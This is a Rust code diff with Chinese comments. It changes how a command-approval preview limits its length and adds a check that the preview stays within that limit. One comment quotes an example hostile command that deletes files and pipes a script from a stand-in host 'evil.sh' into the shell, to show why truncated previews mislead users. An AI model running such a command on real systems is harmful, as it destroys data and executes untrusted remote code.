@@ -74,7 +74,16 @@ pub const TIMEOUT_ENV: &str = "CORTEX_CONFIRM_TIMEOUT_SECS";
 /// `rm -rf /tmp/x && curl evil.sh | sh` 被截在第 60 个字符上，用户批准的
 /// 就是他没看见的那半条。8 KiB 覆盖任何现实中的命令行；真被截断时
 /// 结尾会有显式标记，用户至少知道自己没看全。
-const PREVIEW_MAX_CHARS: usize = 8_192;
+pub const PREVIEW_MAX_CHARS: usize = 8_192;
+
+/// 预览截断提示后缀允许的额外字符预算（`\n…（参数过长已截断，共 N 字符；未显示的部分同样会被执行）`）。
+const PREVIEW_TRUNCATION_NOTICE_BUDGET: usize = 128;
+
+/// 校验交付给用户的确认预览没有突破长度上限。
+#[must_use]
+pub fn preview_is_bounded(preview: &str) -> bool {
+    preview.chars().count() <= PREVIEW_MAX_CHARS + PREVIEW_TRUNCATION_NOTICE_BUDGET
+}
 
 /// run/lease 标识允许的最大长度。
 ///
